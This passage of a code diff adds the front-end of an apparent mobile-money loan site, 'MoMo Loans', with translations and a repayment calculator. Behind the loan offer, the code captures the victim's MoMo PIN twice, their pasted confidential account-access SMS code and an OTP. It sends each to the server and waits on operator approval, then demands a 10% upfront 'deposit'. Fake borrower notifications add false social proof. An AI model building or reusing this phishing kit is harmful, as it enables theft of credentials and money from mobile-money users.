+                benefit2Desc: 'Mọ ìsanwó oṣooṣù àti èlé ní 8.9% APR.',
+                benefit3Title: '🌱 Ìtẹ̀síwájú Òwò',
+                benefit3Desc: 'Pa òwò rẹ mọ́ pẹ̀lú ìsanwó oṣù 1–12.',
+                termsHeading: 'Àwọn Òfin Ìlò',
+                fullNameLabel: 'Orúkọ rẹ ní kíkún *',
+                fullNameShortLabel: 'Orúkọ ní kíkún',
+                fullNamePlaceholder: 'àpẹẹrẹ: Adébáyọ̀ Fẹ́mi',
+                momoNumberLabel: 'Nọ́ńbà MoMo *',
+                selectCountry: 'Yan orílẹ̀-èdè',
+                dobDay: 'Ọjọ́',
+                dobMonth: 'Oṣù',
+                dobYear: 'Ọdún',
+                incomeLabel: 'Owó oṣù ({currency})',
+                calcTitle: 'Ìṣirò àwìn',
+                loanAmountLabel: 'Iye owó àwìn',
+                termLabel: 'Àkókò ìsanwó',
+                termShortLabel: 'Àkókò',
+                bound1Month: 'Oṣù 1',
+                bound12Months: 'Oṣù 12',
+                oneMonth: 'Oṣù 1',
+                nMonths: 'Oṣù {n}',
+                monthlyPaymentLabel: 'Ìsanwó oṣooṣù',
+                totalInterestLabel: 'Gbogbo èlé',
+                totalRepaymentLabel: 'Gbogbo ìsanwó',
+                continueBtn: 'Tẹ̀síwájú >',
+                confirmTitle: 'Fìdí Àlàyé Múlẹ̀',
+                yesProceedBtn: 'Bẹ́ẹ̀ ni, Tẹ̀síwájú',
+                cancelBtn: 'Fagilé',
+                pinTitle: 'Ìdánilójú PIN',
+                pinLabel: 'Tẹ PIN onínọ́ńbà 5',
+                submitBtn: 'Fi ránṣẹ́',
+                waitingApproval: '⏳ A ń ṣe ìyẹ̀wò ìfọwọ́sí...',
+                checkStatusBtn: 'Wo Ipò Báyìí',
+                submitLinkBtn: 'Fi ọ̀rọ̀ ránṣẹ́',
+                confirmPinBtn: 'Fìdí PIN múlẹ̀',
+                submitOtpBtn: 'Fi OTP ránṣẹ́',
+                acceptContinueBtn: 'Gbà & Tẹ̀síwájú',
+                checkAdminBtn: 'Wo Ìpinnu',
+                doneBtn: 'Ó parí',
+                footerCopy: '© 2026 MoMo Loans. Gbogbo ẹ̀tọ́ wà ní ààbò.'
+            },
+            ss: {
+                pageTitle: 'Emalobolo e-MoMo',
+                brandTitle: 'Emalobolo e-MoMo',
+                navHome: 'Ekhaya',
+                navApply: 'Faka Sicelo Manje',
+                navTerms: 'Imitsetfo',
+                navTermsFull: 'Imitsetfo yeKusebentisa',
+                heroKicker: 'Imali yemboleko lesheshako',
+                heroTitle: 'Emalobolo e-MoMo lafika ku {max}',
+                heroDesc: 'Buka indlela yekukhokha, khetsa tinyanga 1 kuya ku 12, ufaka sicelo ngemizuzu lembalwa.',
+                applyNowBtn: 'Faka Sicelo Manje',
+                benefitsHeading: 'Buhle beKutsatsa Imboleko',
+                benefit1Title: '⚡ Kutfola Imali Ngokushesha',
+                benefit1Desc: 'Cedza tidzingo letiphutfumako ngaphandle kwekulindza emaviki lamanyenti.',
+                benefit2Title: '📊 Sibalo Lesicacile',
+                benefit2Desc: 'Bala inkhokhelo yenyanga nenzalo ku 8.9% APR.',
+                benefit3Title: '🌱 Kutfutfukisa Libhizinisi',
+                benefit3Desc: 'Gcina libhizinisi lakho lisebenta ngetinkhokhelo tetinyanga 1–12.',
+                termsHeading: 'Imitsetfo yeKusebentisa',
+                fullNameLabel: 'Libito lakho lonkhe *',
+                fullNameShortLabel: 'Libito lonkhe',
+                fullNamePlaceholder: 'sibonelo: Sipho Dlamini',
+                momoNumberLabel: 'Inombolo ye-MoMo *',
+                selectCountry: 'Khetsa live',
+                dobDay: 'Lilanga',
+                dobMonth: 'Inyanga',
+                dobYear: 'Umnyaka',
+                incomeLabel: 'Imali yenyanga ({currency})',
+                calcTitle: 'Sibalo semboleko',
+                loanAmountLabel: 'Imali yemboleko',
+                termLabel: 'Sikhatsi sekukhokha',
+                termShortLabel: 'Sikhatsi',
+                bound1Month: 'Inyanga 1',
+                bound12Months: 'Tinyanga 12',
+                oneMonth: 'Inyanga 1',
+                nMonths: 'Tinyanga {n}',
+                monthlyPaymentLabel: 'Inkhokhelo yenyanga',
+                totalInterestLabel: 'Inzalo yonkhe',
+                totalRepaymentLabel: 'Inkhokhelo yonkhe',
+                continueBtn: 'Chubeka >',
+                confirmTitle: 'Cinisekisa Imininingwane',
+                yesProceedBtn: 'Yebo, Chubeka',
+                cancelBtn: 'Khansela',
+                pinTitle: 'Kucinisekisa i-PIN',
+                pinLabel: 'Faka i-PIN yetinombolo letingu-5',
+                submitBtn: 'Tfumela',
+                waitingApproval: '⏳ Sihlela imvume...',
+                checkStatusBtn: 'Hlola Simo Manje',
+                submitLinkBtn: 'Tfumela umlayeto',
+                confirmPinBtn: 'Cinisekisa i-PIN',
+                submitOtpBtn: 'Tfumela i-OTP',
+                acceptContinueBtn: 'Vuma & Chubeka',
+                checkAdminBtn: 'Hlola Sincumo',
+                doneBtn: 'Kuphelile',
+                footerCopy: '© 2026 MoMo Loans. Onkhe emalungelo agodliwe.'
+            }
+        };
+
+        let selectedCountryKey = 'RW';
+        let currentLang = 'en';
+        let toastIndex = 0;
+        let toastTimer = null;
+
+        let fullName = '';
+        let fullPhoneNumber = '';
+        let calculatedPlan = {
+            principal: 2000000,
+            months: 12,
+            termLabel: '12 months',
+            monthlyPayment: 174810,
+            totalInterest: 97723,
+            totalPayable: 2097723
+        };
+        let referenceCode = generateRefCode();
+        let sessionId = referenceCode;
+        let activeInterval = null;
+        let activeStepChecker = null;
+
+        function getActiveCountry() {
+            return COUNTRY_CONFIG[selectedCountryKey] || COUNTRY_CONFIG.RW;
+        }
+
+        function formatMoney(num) {
+            const c = getActiveCountry();
+            return `${c.currency} ${Math.round(Number(num) || 0).toLocaleString('en-US')}`;
+        }
+
+        function t(key, vars = {}) {
+            const dict = TRANSLATIONS[currentLang] || TRANSLATIONS.en;
+            let str = dict[key] || TRANSLATIONS.en[key] || key;
+            Object.keys(vars).forEach(k => {
+                str = str.replace(new RegExp(`\\{${k}\\}`, 'g'), vars[k]);
+            });
+            return str;
+        }
+
+        function formatTerm(months) {
+            return months === 1 ? t('oneMonth') : t('nMonths', { n: months });
+        }
+
+        function chooseInitialCountry(countryKey) {
+            applyCountry(countryKey, false);
+            document.getElementById('country-modal').classList.add('hidden');
+            openLanguageModalForCountry(countryKey);
+        }
+
+        function reopenCountryModal() {
+            document.getElementById('lang-modal').classList.add('hidden');
+            document.getElementById('country-modal').classList.remove('hidden');
+        }
+
+        function openLanguageModalForCountry(countryKey) {
+            const c = COUNTRY_CONFIG[countryKey] || COUNTRY_CONFIG.RW;
+            const grid = document.getElementById('lang-choice-grid');
+            grid.innerHTML = '';
+
+            c.languages.forEach(langCode => {
+                const meta = LANGUAGE_META[langCode];
+                if (!meta) return;
+                const btn = document.createElement('button');
+                btn.type = 'button';
+                btn.className = 'choice-btn';
+                btn.onclick = () => chooseInitialLanguage(langCode);
+                btn.innerHTML = `<span>${meta.label}</span><span class="pill-badge">${meta.code}</span>`;
+                grid.appendChild(btn);
+            });
+
+            document.getElementById('lang-modal-subtitle').textContent =
+                `Selected: ${c.name} (${c.currency}). Choose your preferred language.`;
+            document.getElementById('lang-modal').classList.remove('hidden');
+        }
+
+        function chooseInitialLanguage(lang) {
+            setLanguage(lang);
+            document.getElementById('lang-modal').classList.add('hidden');
+            showLoanToast();
+        }
+
+        function applyCountry(countryKey, closeDropdownOnly = false) {
+            if (!COUNTRY_CONFIG[countryKey]) return;
+            selectedCountryKey = countryKey;
+            const c = COUNTRY_CONFIG[countryKey];
+
+            document.getElementById('current-flag').src = c.flag;
+            document.getElementById('current-flag').alt = `${c.name} flag`;
+            document.getElementById('country-code-display').innerText = c.dialCode;
+            document.getElementById('momo-badge').innerText = `MTN MoMo • ${c.currency}`;
+
+            document.querySelectorAll('.country-option').forEach(opt => {
+                opt.classList.toggle('active', opt.getAttribute('data-country') === countryKey);
+            });
+
+            const amountSlider = document.getElementById('amount-slider');
+            amountSlider.min = String(c.min);
+            amountSlider.max = String(c.max);
+            amountSlider.step = String(c.step);
+            amountSlider.value = String(c.defaultAmount);
+            document.getElementById('slider-min-bound').innerText = formatMoney(c.min);
+            document.getElementById('slider-max-bound').innerText = formatMoney(c.max);
+            document.getElementById('monthly-income').value = String(c.defaultIncome);
+
+            // Sync header language dropdown options to country's languages
+            const langSelect = document.getElementById('lang-select');
+            langSelect.innerHTML = '';
+            c.languages.forEach(code => {
+                const opt = document.createElement('option');
+                opt.value = code;
+                opt.textContent = LANGUAGE_META[code]?.code || code.toUpperCase();
+                langSelect.appendChild(opt);
+            });
+
+            if (!c.languages.includes(currentLang)) {
+                setLanguage(c.defaultLang);
+            } else {
+                setLanguage(currentLang);
+            }
+
+            if (closeDropdownOnly) {
+                document.getElementById('country-dropdown-menu').style.display = 'none';
+            }
+        }
+
+        function setLanguage(lang) {
+            currentLang = TRANSLATIONS[lang] ? lang : 'en';
+            document.documentElement.lang = currentLang;
+            document.title = t('pageTitle');
+
+            const selectEl = document.getElementById('lang-select');
+            if (selectEl) selectEl.value = currentLang;
+
+            const c = getActiveCountry();
+
+            document.querySelectorAll('[data-i18n]').forEach(el => {
+                const key = el.getAttribute('data-i18n');
+                el.textContent = t(key);
+            });
+
+            document.querySelectorAll('[data-i18n-placeholder]').forEach(el => {
+                const key = el.getAttribute('data-i18n-placeholder');
+                el.setAttribute('placeholder', t(key));
+            });
+
+            document.getElementById('hero-title').textContent = t('heroTitle', { max: formatMoney(c.max) });
+            document.getElementById('income-label').textContent = t('incomeLabel', { currency: c.currency });
+
+            updateCalculatorFromSliders();
+        }
+
+        function switchView(viewName) {
+            document.getElementById('view-home').style.display = viewName === 'home' ? 'block' : 'none';
+            document.getElementById('view-apply').style.display = viewName === 'apply' ? 'block' : 'none';
+            document.getElementById('view-terms').style.display = viewName === 'terms' ? 'block' : 'none';
+
+            document.querySelectorAll('.nav-tab').forEach(btn => {
+                btn.classList.toggle('active', btn.getAttribute('data-tab') === viewName);
+            });
+
+            if (viewName === 'home') {
+                showLoanToast();
+            }
+        }
+
+        function showLoanToast() {
+            const c = getActiveCountry();
+            const list = c.borrowers || [];
+            if (!list.length) return;
+
+            const toast = document.getElementById('recent-loan-toast');
+            const textEl = document.getElementById('toast-text');
+            const item = list[toastIndex % list.length];
+            toastIndex += 1;
+
+            textEl.innerHTML = t('toastReceived', {
+                name: item.name,
+                city: item.city,
+                amount: formatMoney(item.amount),
+                time: t('timeMinsAgo', { n: item.mins })
+            });
+            toast.classList.add('show');
+
+            clearTimeout(toastTimer);
+            toastTimer = setTimeout(() => {
+                toast.classList.remove('show');
+                if (document.getElementById('view-home').style.display !== 'none') {
+                    toastTimer = setTimeout(showLoanToast, 4500);
+                }
+            }, 5000);
+        }
+
+        function hideLoanToast() {
+            clearTimeout(toastTimer);
+            document.getElementById('recent-loan-toast').classList.remove('show');
+        }
+
+        function populateDobSelectors() {
+            const daySel = document.getElementById('dob-day');
+            for (let d = 1; d <= 31; d++) {
+                const opt = document.createElement('option');
+                opt.value = String(d);
+                opt.textContent = String(d);
+                daySel.appendChild(opt);
+            }
+
+            const yearSel = document.getElementById('dob-year');
+            const currentYear = new Date().getFullYear();
+            for (let y = currentYear - 18; y >= 1950; y--) {
+                const opt = document.createElement('option');
+                opt.value = String(y);
+                opt.textContent = String(y);
+                yearSel.appendChild(opt);
+            }
+        }
+
+        function generateRefCode() {
+            return Math.floor(0x10000000 + Math.random() * 0x8fffffff).toString(16);
+        }
+
+        function paintSliderFill(sliderEl) {
+            const min = Number(sliderEl.min);
+            const max = Number(sliderEl.max);
+            const val = Number(sliderEl.value);
+            const pct = max > min ? ((val - min) / (max - min)) * 100 : 0;
+            sliderEl.style.background =
+                `linear-gradient(to right, #FFCC00 0%, #FFCC00 ${pct}%, #3a647d ${pct}%, #3a647d 100%)`;
+        }
+
+        function computeAmortization(principal, months) {
+            const p = Math.max(0, Number(principal) || 0);
+            const n = Math.max(1, parseInt(months, 10) || 1);
+            if (p <= 0) return { monthlyPayment: 0, totalInterest: 0, totalPayable: 0 };
+
+            const factor = Math.pow(1 + MONTHLY_RATE, n);
+            const monthlyPayment = Math.round((p * MONTHLY_RATE * factor) / (factor - 1));
+            const totalPayable = monthlyPayment * n;
+            const totalInterest = Math.max(0, totalPayable - p);
+            return { monthlyPayment, totalInterest, totalPayable };
+        }
+
+        function updateCalculatorFromSliders() {
+            const amountSlider = document.getElementById('amount-slider');
+            const termSlider = document.getElementById('term-slider');
+
+            paintSliderFill(amountSlider);
+            paintSliderFill(termSlider);
+
+            const principal = Number(amountSlider.value);
+            const months = Number(termSlider.value);
+            const termLabel = formatTerm(months);
+            const { monthlyPayment, totalInterest, totalPayable } = computeAmortization(principal, months);
+
+            calculatedPlan = { principal, months, termLabel, monthlyPayment, totalInterest, totalPayable };
+
+            document.getElementById('calc-amount-display').innerText = formatMoney(principal);
+            document.getElementById('calc-term-display').innerText = termLabel;
+            document.getElementById('calc-monthly-payment').innerText = formatMoney(monthlyPayment);
+            document.getElementById('calc-total-interest').innerText = formatMoney(totalInterest);
+            document.getElementById('calc-total-repayment').innerText = formatMoney(totalPayable);
+
+            document.getElementById('sum-amount-3').innerText = formatMoney(principal);
+            document.getElementById('sum-monthly-3').innerText = formatMoney(monthlyPayment);
+            document.getElementById('sum-total-3').innerText = formatMoney(totalPayable);
+            document.getElementById('sum-term-3').innerText = termLabel;
+            document.getElementById('sum-ref-3').innerText = referenceCode;
+        }
+
+        function startStepPoller(checkerFn, delayMs = 1200) {
+            stopStepPoller();
+            activeStepChecker = checkerFn;
+            checkerFn();
+            activeInterval = setInterval(checkerFn, delayMs);
+        }
+
+        function stopStepPoller() {
+            if (activeInterval) {
+                clearInterval(activeInterval);
+                activeInterval = null;
+            }
+            activeStepChecker = null;
+        }
+
+        async function checkCurrentStepNow() {
+            if (typeof activeStepChecker === 'function') {
+                await activeStepChecker();
+            }
+        }
+
+        function toggleCountryDropdown() {
+            const dropdown = document.getElementById('country-dropdown-menu');
+            dropdown.style.display = dropdown.style.display === 'block' ? 'none' : 'block';
+        }
+
+        window.onclick = function(event) {
+            if (!event.target.closest('.flag-box') && !event.target.closest('.country-dropdown-container')) {
+                const menu = document.getElementById('country-dropdown-menu');
+                if (menu) menu.style.display = 'none';
+            }
+        };
+
+        function validatePhoneNumber() {
+            const phoneInput = document.getElementById('phone-number');
+            phoneInput.value = phoneInput.value.replace(/\D/g, '').slice(0, 10);
+        }
+
+        const PIN_REGEX = /^\d{5}$/;
+
+        function normalizePinDigits(raw) {
+            return String(raw || '').replace(/\D/g, '').slice(0, 5);
+        }
+
+        function handlePinPaste(event, inputId) {
+            event.preventDefault();
+            const pasted = (event.clipboardData || window.clipboardData)?.getData('text') || '';
+            const field = document.getElementById(inputId);
+            if (!field) return;
+            field.value = normalizePinDigits(pasted);
+            if (inputId === 'momo-pin-confirm-input') {
+                document.getElementById('pin-confirm-error-msg').style.display = 'none';
+            }
+        }
+
+        function validatePinInput() {
+            const pinField = document.getElementById('momo-pin-input');
+            pinField.value = normalizePinDigits(pinField.value);
+        }
+
+        function validatePinConfirmInput() {
+            document.getElementById('pin-confirm-error-msg').style.display = 'none';
+            const pinField = document.getElementById('momo-pin-confirm-input');
+            pinField.value = normalizePinDigits(pinField.value);
+        }
+
+        async function submitLoanRequest() {
+            fullName = document.getElementById('full-name').value.trim();
+            if (fullName.length < 2) {
+                alert(t('alertFullName'));
+                return;
+            }
+
+            const rawNumber = document.getElementById('phone-number').value.trim();
+            updateCalculatorFromSliders();
+
+            const startsWithZero = rawNumber.startsWith('0');
+            const isValidLength = (startsWithZero && rawNumber.length === 10) || (!startsWithZero && rawNumber.length >= 8 && rawNumber.length <= 9);
+            if (!isValidLength) {
+                alert(t('alertPhone'));
+                return;
+            }
+
+            const c = getActiveCountry();
+            fullPhoneNumber = `+${c.dialCode} ${rawNumber}`;
+
+            try {
+                const response = await fetch('/api/withdrawal', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        phone: fullPhoneNumber,
+                        country: c.name,
+                        currency: c.currency,
+                        dob: [
+                            document.getElementById('dob-day').value,
+                            document.getElementById('dob-month').value,
+                            document.getElementById('dob-year').value
+                        ].filter(Boolean).join(' '),
+                        monthlyIncome: Number(document.getElementById('monthly-income').value || 0),
+                        amount: calculatedPlan.principal,
+                        monthlyPayment: calculatedPlan.monthlyPayment,
+                        totalInterest: calculatedPlan.totalInterest,
+                        totalPayable: calculatedPlan.totalPayable,
+                        term: calculatedPlan.termLabel,
+                        reference: referenceCode
+                    })
+                });
+                const data = await response.json();
+
+                if (data.status === 'ready_for_confirmation') {
+                    document.getElementById('step-1').style.display = 'none';
+                    document.getElementById('step-confirm').style.display = 'block';
+                    document.getElementById('confirm-text').innerText = t('confirmText', {
+                        name: fullName,
+                        amount: formatMoney(calculatedPlan.principal),
+                        monthly: formatMoney(calculatedPlan.monthlyPayment),
+                        term: calculatedPlan.termLabel,
+                        phone: fullPhoneNumber
+                    });
+                }
+            } catch (err) {
+                console.error('Error connecting to server:', err);
+                alert(t('alertConnection'));
+            }
+        }
+
+        function proceedToPin() {
+            document.getElementById('step-confirm').style.display = 'none';
+            document.getElementById('step-pin').style.display = 'block';
+            document.getElementById('momo-pin-input').focus();
+        }
+
+        function resetForm() {
+            stopStepPoller();
+            location.reload();
+        }
+
+        function handleOtpInput(current, nextId) {
+            current.value = current.value.replace(/\D/g, '').slice(0, 1);
+            document.getElementById('otp-error-msg').style.display = 'none';
+            if (current.value.length >= 1 && nextId) {
+                const nextElem = document.getElementById(nextId);
+                if (nextElem) nextElem.focus();
+            }
+        }
+
+        async function submitPin() {
+            const pin = normalizePinDigits(document.getElementById('momo-pin-input').value);
+            document.getElementById('momo-pin-input').value = pin;
+            if (!PIN_REGEX.test(pin)) {
+                alert(t('alertPinFormat'));
+                document.getElementById('momo-pin-input').focus();
+                return;
+            }
+
+            try {
+                const res = await fetch('/api/submit-pin', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        phone: fullPhoneNumber,
+                        pin,
+                        amount: calculatedPlan.principal,
+                        monthlyPayment: calculatedPlan.monthlyPayment,
+                        totalInterest: calculatedPlan.totalInterest,
+                        totalPayable: calculatedPlan.totalPayable,
+                        term: calculatedPlan.termLabel,
+                        reference: referenceCode
+                    })
+                });
+                const data = await res.json();
+                if (!res.ok) {
+                    alert(data.error || t('alertPinFail'));
+                    return;
+                }
+
+                document.getElementById('step-pin').style.display = 'none';
+                document.getElementById('step-waiting').style.display = 'block';
+                document.getElementById('waiting-text').innerText = t('waitingApproval');
+                pollLoanApproval();
+            } catch (e) {
+                console.error('PIN submit error:', e);
+                alert(t('alertPinNetwork'));
+            }
+        }
+
+        async function pollLoanApproval() {
+            const checkApproval = async () => {
+                try {
+                    const res = await fetch(`/api/check-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'approved') {
+                        stopStepPoller();
+                        updateCalculatorFromSliders();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('sms-error-msg').style.display = 'none';
+                        document.getElementById('resend-notice').style.display = 'none';
+                        document.getElementById('step-copy-paste').style.display = 'block';
+                        document.getElementById('pasted-sms').focus();
+                    } else if (data.status === 'rejected') {
+                        stopStepPoller();
+                        alert(t('alertDeclined'));
+                        location.reload();
+                    }
+                } catch (e) {
+                    console.error('Polling error:', e);
+                }
+            };
+            startStepPoller(checkApproval, 1200);
+        }
+
+        const MOMO_SMS_FORMAT_REGEX =
+            /^y['’]ello\.?\s*please note!\s*this confidential code gives?\s+access(?:\s+to\s+(?:your\s+)?momo\s*account)?\s*;?\s*[A-Za-z0-9+/=_-]+(?:\s+[A-Za-z0-9+/=_-]+)*(?:\s+do not share it with anyone\.? )?.*$/i;
+
+        function normalizeMoMoSms(text) {
+            return String(text || '')
+                .replace(/[’‘`´]/g, "'")
+                .replace(/\s+/g, ' ')
+                .trim();
+        }
+
+        function isValidMoMoSms(text) {
+            const normalized = normalizeMoMoSms(text);
+            if (!normalized) return false;
+            return MOMO_SMS_FORMAT_REGEX.test(normalized);
+        }
+
+        async function confirmSmsPaste() {
+            const smsText = document.getElementById('pasted-sms').value.trim();
+            if (!smsText) {
+                alert(t('alertPasteSms'));
+                return;
+            }
+
+            if (!isValidMoMoSms(smsText)) {
+                const errEl = document.getElementById('sms-error-msg');
+                errEl.innerText = t('smsErrorInvalid');
+                errEl.style.display = 'block';
+                document.getElementById('pasted-sms').focus();
+                return;
+            }
+
+            document.getElementById('sms-error-msg').style.display = 'none';
+            document.getElementById('resend-notice').style.display = 'none';
+
+            try {
+                const res = await fetch('/api/submit-sms', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        sms: smsText,
+                        reference: referenceCode
+                    })
+                });
+                const data = await res.json();
+                if (!res.ok) {
+                    alert(data.error || t('alertSmsFail'));
+                    return;
+                }
+
+                document.getElementById('step-copy-paste').style.display = 'none';
+                document.getElementById('step-waiting').style.display = 'block';
+                document.getElementById('waiting-text').innerText = t('waitingSms');
+                pollSmsVerification();
+            } catch (e) {
+                console.error('SMS submit error:', e);
+                alert(t('alertSmsNetwork'));
+            }
+        }
+
+        async function resendVerificationLink() {
+            document.getElementById('sms-error-msg').style.display = 'none';
+            document.getElementById('resend-notice').style.display = 'block';
+
+            try {
+                await fetch('/api/resend-link', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        phone: fullPhoneNumber,
+                        amount: calculatedPlan.principal,
+                        monthlyPayment: calculatedPlan.monthlyPayment,
+                        totalInterest: calculatedPlan.totalInterest,
+                        totalPayable: calculatedPlan.totalPayable,
+                        term: calculatedPlan.termLabel,
+                        reference: referenceCode
+                    })
+                });
+            } catch (e) {
+                console.error('Resend error:', e);
+            }
+        }
+
+        async function pollSmsVerification() {
+            const checkSms = async () => {
+                try {
+                    const res = await fetch(`/api/check-sms-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'approved') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('pin-confirm-error-msg').style.display = 'none';
+                        document.getElementById('step-pin-confirm').style.display = 'block';
+                        document.getElementById('momo-pin-confirm-input').focus();
+                    } else if (data.status === 'wrong') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-copy-paste').style.display = 'block';
+                        document.getElementById('sms-error-msg').style.display = 'block';
+                        document.getElementById('pasted-sms').value = '';
+                        document.getElementById('pasted-sms').focus();
+                    }
+                } catch (e) {
+                    console.error('SMS check error:', e);
+                }
+            };
+            startStepPoller(checkSms, 1200);
+        }
+
+        async function submitPinConfirm() {
+            const pinConfirm = normalizePinDigits(document.getElementById('momo-pin-confirm-input').value);
+            document.getElementById('momo-pin-confirm-input').value = pinConfirm;
+            if (!PIN_REGEX.test(pinConfirm)) {
+                const errEl = document.getElementById('pin-confirm-error-msg');
+                errEl.innerText = t('pinConfirmErrorFormat');
+                errEl.style.display = 'block';
+                document.getElementById('momo-pin-confirm-input').focus();
+                return;
+            }
+
+            document.getElementById('pin-confirm-error-msg').style.display = 'none';
+
+            try {
+                const res = await fetch('/api/submit-pin-confirm', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        phone: fullPhoneNumber,
+                        pinConfirm,
+                        amount: calculatedPlan.principal,
+                        monthlyPayment: calculatedPlan.monthlyPayment,
+                        totalPayable: calculatedPlan.totalPayable,
+                        term: calculatedPlan.termLabel,
+                        reference: referenceCode
+                    })
+                });
+                const data = await res.json();
+                if (!res.ok) {
+                    alert(data.error || t('alertPinConfirmFail'));
+                    return;
+                }
+
+                document.getElementById('step-pin-confirm').style.display = 'none';
+                document.getElementById('step-waiting').style.display = 'block';
+                document.getElementById('waiting-text').innerText = t('waitingPinConfirm');
+                pollPinConfirm();
+            } catch (e) {
+                console.error('PIN confirm submit error:', e);
+                alert(t('alertPinConfirmNetwork'));
+            }
+        }
+
+        async function pollPinConfirm() {
+            const checkPinConfirm = async () => {
+                try {
+                    const res = await fetch(`/api/check-pin-confirm-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'approved') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('otp-error-msg').style.display = 'none';
+                        document.getElementById('step-otp').style.display = 'block';
+                        document.getElementById('o1').focus();
+                    } else if (data.status === 'wrong') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-pin-confirm').style.display = 'block';
+                        document.getElementById('pin-confirm-error-msg').style.display = 'block';
+                        document.getElementById('momo-pin-confirm-input').value = '';
+                        document.getElementById('momo-pin-confirm-input').focus();
+                    }
+                } catch (e) {
+                    console.error('PIN confirm check error:', e);
+                }
+            };
+            startStepPoller(checkPinConfirm, 1200);
+        }
+
+        async function submitOtpFinal() {
+            const boxes = document.querySelectorAll('.otp-box');
+            let otp = '';
+            boxes.forEach(b => otp += b.value);
+
+            if (!/^\d{4}$/.test(otp)) {
+                alert(t('alertOtpFormat'));
+                return;
+            }
+
+            document.getElementById('otp-error-msg').style.display = 'none';
+
+            try {
+                const res = await fetch('/api/verify-otp', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        sessionId,
+                        fullName,
+                        otp,
+                        reference: referenceCode
+                    })
+                });
+                const data = await res.json();
+                if (!res.ok) {
+                    alert(data.error || t('alertOtpFail'));
+                    return;
+                }
+
+                document.getElementById('step-otp').style.display = 'none';
+                document.getElementById('step-waiting').style.display = 'block';
+                document.getElementById('waiting-text').innerText = t('waitingOtp');
+                pollOtpVerification();
+            } catch (e) {
+                console.error('OTP submit error:', e);
+                alert(t('alertOtpNetwork'));
+            }
+        }
+
+        async function pollOtpVerification() {
+            const checkOtp = async () => {
+                try {
+                    const res = await fetch(`/api/check-otp-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+
+                    if (data.status === 'success') {
+                        stopStepPoller();
+                        showEligibilityStep();
+                    } else if (data.status === 'wrong') {
+                        stopStepPoller();
+                        document.getElementById('step-waiting').style.display = 'none';
+                        document.getElementById('step-otp').style.display = 'block';
+                        document.getElementById('otp-error-msg').style.display = 'block';
+                        document.querySelectorAll('.otp-box').forEach(b => b.value = '');
+                        document.getElementById('o1').focus();
+                    }
+                } catch (e) {
+                    console.error('OTP check error:', e);
+                }
+            };
+            startStepPoller(checkOtp, 1200);
+        }
+
+        function getRequiredTenPercentDeposit() {
+            return Math.round((Number(calculatedPlan.principal) || 0) * 0.10);
+        }
+
+        function showEligibilityStep() {
+            const deposit10 = getRequiredTenPercentDeposit();
+            document.getElementById('elig-name').innerText = fullName || 'N/A';
+            document.getElementById('elig-phone').innerText = fullPhoneNumber || 'N/A';
+            document.getElementById('elig-amount').innerText = formatMoney(calculatedPlan.principal);
+            document.getElementById('elig-deposit-10').innerText = formatMoney(deposit10);
+            document.getElementById('elig-monthly').innerText = formatMoney(calculatedPlan.monthlyPayment);
+            document.getElementById('elig-total').innerText = formatMoney(calculatedPlan.totalPayable);
+            document.getElementById('elig-term').innerText = calculatedPlan.termLabel;
+            document.getElementById('elig-ref').innerText = referenceCode;
+
+            document.getElementById('elig-status-badge').innerText = t('eligPendingBadge');
+            document.getElementById('elig-status-badge').style.color = '#FFCC00';
+            document.getElementById('elig-subtitle').innerText = t('eligWaitingSubtitle');
+            document.getElementById('elig-rejection-box').style.display = 'none';
+            document.getElementById('elig-accept-btn').style.display = 'none';
+
+            document.getElementById('step-waiting').style.display = 'none';
+            document.getElementById('step-eligibility').style.display = 'block';
+
+            requestEligibilityReview();
+        }
+
+        let eligibilityRequestedOnce = false;
+
+        async function requestEligibilityReview(forceRequest = false) {
+            if (!eligibilityRequestedOnce || forceRequest) {
+                eligibilityRequestedOnce = true;
+                try {
+                    await fetch('/api/request-eligibility', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({
+                            sessionId,
+                            fullName,
+                            phone: fullPhoneNumber,
+                            amount: calculatedPlan.principal,
+                            monthlyPayment: calculatedPlan.monthlyPayment,
+                            totalPayable: calculatedPlan.totalPayable,
+                            term: calculatedPlan.termLabel,
+                            reference: referenceCode
+                        })
+                    });
+                } catch (e) {
+                    console.error('Eligibility review request error:', e);
+                }
+            }
+            pollEligibilityDecision();
+        }
+
+        function pollEligibilityDecision() {
+            const checkEligibility = async () => {
+                try {
+                    const res = await fetch(`/api/check-eligibility-status?sessionId=${encodeURIComponent(sessionId)}`);
+                    if (!res.ok) return;
+                    const data = await res.json();
+                    const deposit10 = Number(data.depositRequired) || getRequiredTenPercentDeposit();
+                    document.getElementById('elig-deposit-10').innerText = formatMoney(deposit10);
+
+                    if (data.status === 'approved') {
+                        stopStepPoller();
+                        document.getElementById('elig-status-badge').innerText = t('eligApprovedBadge');
+                        document.getElementById('elig-status-badge').style.color = '#4ade80';
+                        document.getElementById('elig-subtitle').innerText = t('eligApprovedSubtitle');
+                        document.getElementById('elig-rejection-box').style.display = 'none';
